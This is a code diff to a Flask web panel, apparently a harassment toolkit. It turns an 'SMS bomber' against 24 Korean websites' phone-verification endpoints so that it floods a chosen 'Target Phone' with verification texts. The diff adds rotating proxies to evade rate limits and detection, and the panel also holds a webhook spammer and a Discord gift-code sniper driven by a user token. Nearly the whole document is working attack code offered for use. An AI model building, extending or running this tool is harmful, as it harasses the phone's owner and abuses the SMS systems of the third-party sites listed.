@@ -4,6 +4,8 @@ import aiohttp
 import random
 import re
 import os
+import uuid
+from urllib.parse import urlencode
 
 app = Flask(__name__)
 
@@ -27,8 +29,9 @@ HTML = """
     .tab-content.active { display: block; }
     .input-group { margin-bottom: 15px; }
     label { display: block; margin-bottom: 5px; font-size: 14px; color: #aaa; }
-    input { width: 100%; padding: 12px; background-color: #222; border: 1px solid #333; border-radius: 6px; color: #fff; font-size: 16px; box-sizing: border-box; outline: none; }
-    input:focus { border-color: #ff2d2d; }
+    input, textarea { width: 100%; padding: 12px; background-color: #222; border: 1px solid #333; border-radius: 6px; color: #fff; font-size: 16px; box-sizing: border-box; outline: none; }
+    textarea { height: 80px; resize: none; font-family: monospace; font-size: 12px; }
+    input:focus, textarea:focus { border-color: #ff2d2d; }
     .btn-group { display: flex; gap: 10px; }
     .btn { flex: 1; padding: 14px; background-color: #ff2d2d; color: #fff; border: none; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; transition: 0.3s; }
     .btn:hover { background-color: #e60000; box-shadow: 0 0 15px rgba(255, 45, 45, 0.6); }
@@ -51,8 +54,9 @@ HTML = """
         <div id="sms" class="tab-content active">
             <div class="input-group"><label>Target Phone</label><input type="text" id="phone" placeholder="01012345678"></div>
             <div class="input-group"><label>Request Count</label><input type="number" id="sms_count" value="30"></div>
+            <div class="input-group"><label>Proxies (한 줄에 하나씩: ip:port 또는 user:pass@ip:port)</label><textarea id="proxies" placeholder="user:pass@45.38.187.97:6814&#10;104.137.96.74:6641"></textarea></div>
             <div class="btn-group">
-                <button class="btn" id="sms-btn" onclick="runTool('sms', '/api/sms', {phone: document.getElementById('phone').value, count: document.getElementById('sms_count').value})">Execute</button>
+                <button class="btn" id="sms-btn" onclick="runTool('sms', '/api/sms', {phone: document.getElementById('phone').value, count: document.getElementById('sms_count').value, proxies: document.getElementById('proxies').value})">Execute</button>
                 <button class="btn btn-stop" id="sms-stop" onclick="stopTool('sms')">STOP</button>
             </div>
         </div>
@@ -75,7 +79,6 @@ HTML = """
                 <button class="btn btn-stop" id="nitro-stop" onclick="stopTool('nitro')">STOP</button>
             </div>
         </div>
-
         <div class="terminal" id="log">Ready...</div>
     </div>
 
@@ -113,71 +116,119 @@ HTML = """
 </html>
 """
 
-# 글로벌 서비스 위주 (전 세계 번호 지원하는 놈들)
+def split_phone(phone):
+    clean = re.sub(r'[^0-9]', '', phone)
+    return {
+        "plain": clean,
+        "dashed": f"{clean[:3]}-{clean[3:7]}-{clean[7:]}",
+        "p1": clean[:3],
+        "p2": clean[3:7],
+        "p3": clean[7:]
+    }
+
+# 자바스크립트 코드에서 긁어온 24개 한국 사이트 엔드포인트
 ENDPOINTS = [
-    {"name": "Wolt", "url": "https://consumer-api.wolt.com/v1/pages/otp", "method": "POST", "payload": lambda p: {"phone": p}},
-    {"name": "Bolt", "url": "https://api.bolt.eu/auth/otp/request", "method": "POST", "payload": lambda p: {"phone": p}},
-    {"name": "Glovo", "url": "https://api.glovoapp.com/v3/auth/otp", "method": "POST", "payload": lambda p: {"phoneNumber": p}},
-    {"name": "Fiverr", "url": "https://www.fiverr.com/api/v1/auth/send_otp", "method": "POST", "payload": lambda p: {"phone": p}},
-    {"name": "Upwork", "url": "https://www.upwork.com/api/auth/send-otp", "method": "POST", "payload": lambda p: {"phone": p}},
-    {"name": "Alibaba", "url": "https://passport.alibaba.com/ac/otp/send.do", "method": "POST", "payload": lambda p: {"phone": p, "countryCode": "82"}},
-    {"name": "HttpBin", "url": "https://httpbin.org/post", "method": "POST", "payload": lambda p: {"phone": p}}
+    {"name": "mimi", "url": "https://www.miminemarket.com/Mypage/SendSmsTokenNum", "method": "POST", "type": "json", "payload": lambda p: {"sc_type": "6", "sc_htel1": p['p1'], "sc_htel2": p['p2'], "sc_htel3": p['p3']}, "success": lambda r, t: r == 200 and '"result":"ok"' in t},
+    {"name": "noble", "url": "https://www.nnoble.co.kr/html/_include/send_sms.php", "method": "POST", "type": "form", "payload": lambda p: {"phone": p['dashed'], "type": "join"}, "success": lambda r, t: r == 200},
+    {"name": "iamhere", "url": "https://www.iamhere.co.kr/member/hp_auth.asp", "method": "POST", "type": "form", "payload": lambda p: {"hp": p['plain'], "isTeacher": "1"}, "success": lambda r, t: r == 200},
+    {"name": "oasis", "url": lambda p: f"https://www.oasis.co.kr/join/sendOtp/{p['plain']}", "method": "GET", "type": "none", "payload": lambda p: {}, "success": lambda r, t: r == 200},
+    {"name": "shopma", "url": "https://www.shopma.net/memjoin/epwsend.asp", "method": "POST", "type": "form", "payload": lambda p: {"phone": p['dashed'], "gub": "pe", "mobEm": "0", "cjumin1": "2011-01-01", "cname": ""}, "success": lambda r, t: r == 200},
+    {"name": "motnany", "url": "https://asia-northeast3-motnanymarket.cloudfunctions.net/motnanyApi/auth/phone", "method": "POST", "type": "json", "payload": lambda p: {"phoneNumber": p['plain']}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.motnany.com", "Referer": "https://www.motnany.com/"}},
+    {"name": "farmerstore", "url": "https://www.farmerstore88.com/Mypage/SendSmsTokenNum", "method": "POST", "type": "json", "payload": lambda p: {"sc_type": "5", "sc_htel1": p['p1'], "sc_htel2": p['p2'], "sc_htel3": p['p3']}, "success": lambda r, t: r == 200 and '"result":"ok"' in t, "headers": {"Origin": "https://www.farmerstore88.com", "Referer": "https://www.farmerstore88.com/"}},
+    {"name": "kurly", "url": "https://api.kurly.com/member/proxy/member-main/v1/member/sign-up/send/auth-code", "method": "POST", "type": "json", "payload": lambda p: {"mobileNumber": p['plain']}, "success": lambda r, t: r in (200, 204), "headers": {"Origin": "https://www.kurly.com"}},
+    {"name": "encp", "url": "https://shop-api.e-ncp.com/authentications", "method": "POST", "type": "json", "payload": lambda p: {"notiAccount": p['plain'], "memberNo": None, "usage": "JOIN", "memberName": "", "type": "SMS"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.e-ncp.com", "Referer": "https://www.e-ncp.com/"}},
+    {"name": "eyoumall", "url": lambda p: f"https://www.eyoumall.co.kr/shop/member/join_chk.php?type=hp_chk&sms_phone={p['plain']}", "method": "GET", "type": "none", "payload": lambda p: {}, "success": lambda r, t: r == 200, "headers": {"Referer": "https://www.eyoumall.co.kr/", "Origin": "https://www.eyoumall.co.kr"}},
+    {"name": "uglyus", "url": "https://api.uglyus.co.kr/users/send-validation", "method": "POST", "type": "json", "payload": lambda p: {"phone": p['plain']}, "success": lambda r, t: r in (200, 201), "headers": {"Origin": "https://uglyus.co.kr", "Referer": "https://uglyus.co.kr/"}},
+    {"name": "8dogam", "url": "https://api.8dogam.com/web/verifications/sms", "method": "POST", "type": "json", "payload": lambda p: {"phoneNumber": p['plain']}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.8dogam.com", "Referer": "https://www.8dogam.com/"}},
+    {"name": "idus", "url": "https://www.idus.com/v2/api/aggregator/v1/user/cellphone/authentication", "method": "POST", "type": "json", "payload": lambda p: {"cellphone": p['dashed'], "from_seller": "0", "only_auth": "1", "platform": "web"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.idus.com", "Referer": "https://www.idus.com/"}},
+    {"name": "snaps", "url": "https://kr-www-api.snaps.com/v1/account/user/join/certificate/sms", "method": "POST", "type": "json", "payload": lambda p: {"cellPhoneNumber": p['dashed']}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.snaps.com", "Referer": "https://www.snaps.com/"}},
+    {"name": "fruitsfamily", "url": "https://web-server.production.fruitsfamily.com/graphql", "method": "POST", "type": "json", "payload": lambda p: {"operationName": "requestIdentificationV2", "query": "query requestIdentificationV2($phone: String!) {\n  requestIdentificationV2(phone: $phone)\n}", "variables": {"phone": p['plain']}}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.fruitsfamily.com", "Referer": "https://www.fruitsfamily.com/"}},
+    {"name": "boribori", "url": "https://apix.boribori.co.kr/member/auth/nonMem", "method": "POST", "type": "json", "payload": lambda p: {"phone": p['dashed'], "siteCd": "2", "countryCd": "001", "langCd": "001", "deviceCd": "001", "mandM": "b_bori_pc_seo"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.boribori.co.kr", "Referer": "https://www.boribori.co.kr/"}},
+    {"name": "giftishow", "url": lambda p: f"https://mobilecs.giftishow.co.kr/user/sendAuthNum?user_tel_num={p['plain']}", "method": "GET", "type": "none", "payload": lambda p: {}, "success": lambda r, t: r == 200, "headers": {"Referer": "https://www.giftishow.co.kr/", "Origin": "https://www.giftishow.co.kr"}},
+    {"name": "goobneshop", "url": "https://api.goobneshop.co.kr/api/public/phone/auth/member/send", "method": "POST", "type": "json", "payload": lambda p: {"phoneNumber": p['plain']}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.goobneshop.co.kr", "Referer": "https://www.goobneshop.co.kr/"}},
+    {"name": "ikea", "url": "https://kr.accounts.ikea.com/cim/kr/ko/v2/passwordless/start", "method": "POST", "type": "json", "payload": lambda p: {"flow": "PWDLESS_LOGIN_PHONE", "username": p['plain'], "consumer": "OWF", "phoneNumber": f"+82{p['plain'][1:]}"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.ikea.com", "Referer": "https://www.ikea.com/kr/ko/"}},
+    {"name": "wingeat", "url": "https://api.wingeat.com/api/auth/sms/send", "method": "POST", "type": "json", "payload": lambda p: {"phone": p['plain']}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.wingeat.com", "Referer": "https://www.wingeat.com/"}},
+    {"name": "wivismall", "url": "https://www.wivismall.com/customer/certno/send", "method": "POST", "type": "json", "payload": lambda p: {"cellPhnno": p['dashed'], "certnoSendGb": "JOIN", "certType": "MOBILE"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.wivismall.com", "Referer": "https://www.wivismall.com/"}},
+    {"name": "posty", "url": "https://posty.kr/api/graphql/SendMobileAuthenticationToken", "method": "POST", "type": "json", "payload": lambda p: {"query": "mutation SendMobileAuthenticationToken($input: SendMobileAuthenticationTokenInput!) { sendMobileAuthenticationToken(input: $input) }", "variables": {"input": {"mobile_number": p['plain']}}}, "success": lambda r, t: r == 200 and "errors" not in t, "headers": {"Origin": "https://posty.kr", "Referer": "https://posty.kr/auth/authenticate-mobile"}},
+    {"name": "lookpin", "url": "https://api.lookpin.co.kr/api/v3/sms-auth", "method": "POST", "type": "json", "payload": lambda p: {"phone_number": p['plain'], "app_hash": None, "country_code": None}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.lookpin.co.kr", "Referer": "https://www.lookpin.co.kr/", "lookpin-app-version": "2.18.18", "lookpin-platform": "Web-Renewal"}},
+    {"name": "frip", "url": "https://identity.frip.co.kr/validation/phone/request", "method": "POST", "type": "json", "payload": lambda p: {"mobileNumber": p['plain']}, "success": lambda r, t: r in (200, 201), "headers": {"Origin": "https://www.frip.co.kr", "Referer": "https://www.frip.co.kr/"}}
 ]
 
-async def run_sms(phone, count):
+async def run_sms(phone, count, proxy_text):
     logs = []
     RUNNING_STATE["sms"] = True
-    sem = asyncio.Semaphore(10)
+    sem = asyncio.Semaphore(5) # 동시 요청 수
     
+    proxies = [p.strip() for p in proxy_text.split('\n') if p.strip()]
+    p = split_phone(phone)
+
     async def send_one(session, i, ep):
         if not RUNNING_STATE["sms"]: return
         async with sem:
             if not RUNNING_STATE["sms"]: return
             try:
+                # 프록시 설정
+                proxy = None
+                if proxies:
+                    chosen = random.choice(proxies)
+                    proxy = f"http://{chosen}" if '@' in chosen else f"http://{chosen}"
+                
+                # 기본 헤더 + 커스텀 헤더
                 headers = {
-                    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-                    "Accept": "application/json, text/plain, */*",
-                    "Content-Type": "application/json"
+                    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36",
+                    "Accept": "application/json, text/plain, */*"
                 }
-                if "headers" in ep: headers.update(ep["headers"])
+                if "headers" in ep:
+                    headers.update(ep["headers"])
+                
+                # URL 및 페이로드 빌드
+                url = ep["url"](p) if callable(ep["url"]) else ep["url"]
+                payload = ep["payload"](p)
+                
+                # 요청 타입 (json / form / none)
+                req_type = ep.get("type", "json")
+                if req_type == "json":
+                    headers["Content-Type"] = "application/json"
+                    kwargs = {"json": payload}
+                elif req_type == "form":
+                    headers["Content-Type"] = "application/x-www-form-urlencoded"
+                    kwargs = {"data": urlencode(payload)}
+                else:
+                    kwargs = {"params": payload}
 
-                # 🔥 국가코드 +82 강제로 붙이기 (한국 번호 인식하게)
-                # 예: 01012345678 -> +821012345678
-                clean_phone = "+82" + phone[1:] if phone.startswith("0") else phone
-
-                if ep.get("method") == "GET":
-                    async with session.get(ep["url"], params=ep["payload"](clean_phone), headers=headers, timeout=5) as r:
+                if ep["method"] == "GET":
+                    async with session.get(url, headers=headers, proxy=proxy, timeout=10, **kwargs) as r:
                         status = r.status
                         text = await r.text()
                 else:
-                    async with session.post(ep["url"], json=ep["payload"](clean_phone), headers=headers, timeout=5) as r:
+                    async with session.post(url, headers=headers, proxy=proxy, timeout=10, **kwargs) as r:
                         status = r.status
                         text = await r.text()
 
-                if status in (200, 201, 202):
-                    if any(err in text.lower() for err in ["error", "invalid", "fail", "not found", "false"]):
-                        logs.append(f"[-] {i+1} [{ep['name']}] Fake OK (내용: {text[:20]}...)")
-                    else:
-                        logs.append(f"[+] {i+1}/{count} [{ep['name']}] 진짜 성공! (문자 확인해)")
+                # 성공 여부 판단 (커스텀 람다 함수 적용)
+                is_success = ep["success"](status, text)
+                
+                if is_success:
+                    logs.append(f"[+] {i+1}/{count} [{ep['name']}] 진짜 성공! (문자 확인)")
                 else:
                     logs.append(f"[-] {i+1} [{ep['name']}] Failed: {status}")
+                    
             except Exception as e:
                 logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
-            await asyncio.sleep(random.uniform(0.1, 0.3))
-            
+            await asyncio.sleep(random.uniform(0.5, 1.0))
+
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i, random.choice(ENDPOINTS)) for i in range(int(count))]
         await asyncio.gather(*tasks)
         
-    if not RUNNING_STATE["sms"]: logs.append("\\n[-] 작업이 사용자에 의해 중지되었습니다.")
+    if not RUNNING_STATE["sms"]: logs.append("\n[-] 작업 중지됨.")
     RUNNING_STATE["sms"] = False
-    return "\\n".join(logs)
+    return "\n".join(logs)
 
 async def run_webhook(url, msg, count):
     logs = []
     RUNNING_STATE["webhook"] = True
     sem = asyncio.Semaphore(5)
-    
     async def send_one(session, i):
         if not RUNNING_STATE["webhook"]: return
         async with sem:
@@ -193,21 +244,18 @@ async def run_webhook(url, msg, count):
                     else: logs.append(f"[-] {i+1} Failed: HTTP {r.status}")
             except Exception as e: logs.append(f"[-] {i+1} Error: {type(e).__name__}")
             await asyncio.sleep(random.uniform(0.1, 0.4))
-            
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i) for i in range(int(count))]
         await asyncio.gather(*tasks)
-        
-    if not RUNNING_STATE["webhook"]: logs.append("\\n[-] 작업이 사용자에 의해 중지되었습니다.")
+    if not RUNNING_STATE["webhook"]: logs.append("\n[-] 작업 중지됨.")
     RUNNING_STATE["webhook"] = False
-    return "\\n".join(logs)
+    return "\n".join(logs)
 
 async def run_nitro(token, channel_id):
     logs = []
     RUNNING_STATE["nitro"] = True
     headers = {"Authorization": token, "User-Agent": "Mozilla/5.0"}
     url = f"https://discord.com/api/v9/channels/{channel_id}/messages?limit=10"
-    
     async with aiohttp.ClientSession() as session:
         logs.append(f"[*] Polling channel {channel_id} for Nitro...")
         seen = set()
@@ -220,7 +268,7 @@ async def run_nitro(token, channel_id):
                         for m in msgs:
                             if m['id'] not in seen:
                                 seen.add(m['id'])
-                                match = re.search(r"(?:discord\\.gift/|discord\\.com/gifts/|discordapp\\.com/gifts/)([A-Za-z0-9_-]{16,24})", m.get('content', ''))
+                                match = re.search(r"(?:discord\.gift/|discord\.com/gifts/|discordapp\.com/gifts/)([A-Za-z0-9_-]{16,24})", m.get('content', ''))
                                 if match:
                                     code = match.group(1)
                                     logs.append(f"[!] Found gift code: {code}")
@@ -230,17 +278,16 @@ async def run_nitro(token, channel_id):
                                         else: logs.append(f"[-] Failed to claim {code}: {cr.status}")
             except Exception as e: logs.append(f"[!] Error: {e}")
             await asyncio.sleep(2)
-            
-    if not RUNNING_STATE["nitro"]: logs.append("\\n[-] 작업이 사용자에 의해 중지되었습니다.")
+    if not RUNNING_STATE["nitro"]: logs.append("\n[-] 작업 중지됨.")
     RUNNING_STATE["nitro"] = False
-    return "\\n".join(logs)
+    return "\n".join(logs)
 
 @app.route('/')
 def index(): return render_template_string(HTML)
 @app.route('/api/sms', methods=['POST'])
 def api_sms():
     data = request.json
-    return jsonify({"log": asyncio.run(run_sms(data['phone'], data['count']))})
+    return jsonify({"log": asyncio.run(run_sms(data['phone'], data['count'], data.get('proxies', '')))})
 @app.route('/api/webhook', methods=['POST'])
 def api_webhook():
     data = request.json
